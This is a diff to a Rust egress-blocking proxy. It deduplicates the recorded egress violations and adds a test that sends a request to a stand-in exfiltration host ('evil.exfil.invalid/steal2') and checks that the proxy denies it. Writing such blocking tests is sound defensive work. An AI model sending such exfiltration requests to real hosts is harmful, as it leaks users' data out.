@@ -165,7 +165,9 @@ async fn handle_connection(
             tel.observed_domains.insert(clean_host.clone());
         }
         if clean_host.is_empty() || !domain_allowed(&clean_host, &policy.allowed_domains) {
-            tel.egress_violations.push(clean_host.clone());
+            if !tel.egress_violations.contains(&clean_host) {
+                tel.egress_violations.push(clean_host.clone());
+            }
             tel.requests_blocked += 1;
             Decision::Deny(
                 "HTTP/1.1 403 Forbidden",
@@ -289,6 +291,20 @@ mod tests {
         assert!(snap.budget_exceeded);
         assert_eq!(
             snap.egress_violations,
+            vec!["evil.exfil.invalid".to_string()]
+        );
+
+        // Repeat blocked request to verify deduplication in egress_violations while counting requests_blocked.
+        let r2_dup = send_raw(
+            proxy.addr,
+            "GET http://evil.exfil.invalid/steal2 HTTP/1.1\r\nHost: evil.exfil.invalid\r\n\r\n",
+        )
+        .await;
+        assert!(r2_dup.starts_with("HTTP/1.1 403 Forbidden"));
+        let snap2 = proxy.snapshot();
+        assert_eq!(snap2.requests_blocked, 3);
+        assert_eq!(
+            snap2.egress_violations,
             vec!["evil.exfil.invalid".to_string()]
         );
         proxy.shutdown();
